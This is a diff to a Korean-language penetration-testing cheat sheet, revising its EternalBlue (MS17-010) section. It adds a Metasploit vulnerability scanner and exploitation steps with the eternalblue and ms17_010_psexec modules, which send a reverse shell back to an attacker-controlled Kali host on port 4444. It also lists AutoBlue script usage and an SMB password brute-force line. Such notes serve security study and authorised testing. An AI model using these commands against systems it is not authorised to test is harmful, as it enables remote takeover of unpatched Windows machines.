@@ -172,17 +172,31 @@ hydra -C user_pass.list smb://<IP> # 위와 같이 smb2 옵션 사용 가능
 
 ## 5. EternalBlue — MS17-010 (CVE-2017-0144)
 
-Windows SMBv1 취약점. Windows XP ~ Windows 2012R2. WannaCry/NotPetya가 사용한 취약점.
+MS17-010은 SMBv1의 여러 취약점을 수정한 보안 공지며 EternalBlue는 그중 CVE-2017-0144와 관련된다. 
+Windows 10과 Windows Server 2016도 영향 대상에 포함되므로 OS 이름만으로 판단하지 말고 SMBv1 사용 여부와 패치 상태를 확인한다.  
 
 ```bash
 # 탐지
 nmap -p 445 --script=smb-vuln-ms17-010 <IP>
 
-# Metasploit (가장 안정적)
+# Metasploit으로 MS17-010 검사
+use auxiliary/scanner/smb/smb_ms17_010
+set RHOSTS <IP>
+run
+
+# Metasploit — EternalBlue 모듈
 use exploit/windows/smb/ms17_010_eternalblue
 set RHOSTS <IP>
 set LHOST <칼리IP>
 set LPORT 4444
+exploit
+
+# 다른 MS17-010 모듈 후보 — 사용 가능한 named pipe 등 조건 확인
+use exploit/windows/smb/ms17_010_psexec
+set RHOSTS <IP>
+set LHOST <칼리IP>
+show options
+check
 exploit
 
 # 수동 (AutoBlue)
@@ -194,6 +208,8 @@ python zzz_exploit.py <IP>              # 익스플로잇
 # checker만
 python3 scanner.py <IP>
 ```
+
+`exploit/windows/smb/psexec`는 관리자 자격증명을 사용하는 원격 실행 모듈이다. `exploit/windows/smb/ms17_010_psexec`는 MS17-010 취약점과 named pipe 등의 조건을 이용한다. 이름이 비슷해도 같은 모듈이 아니다.
 
 ---
 
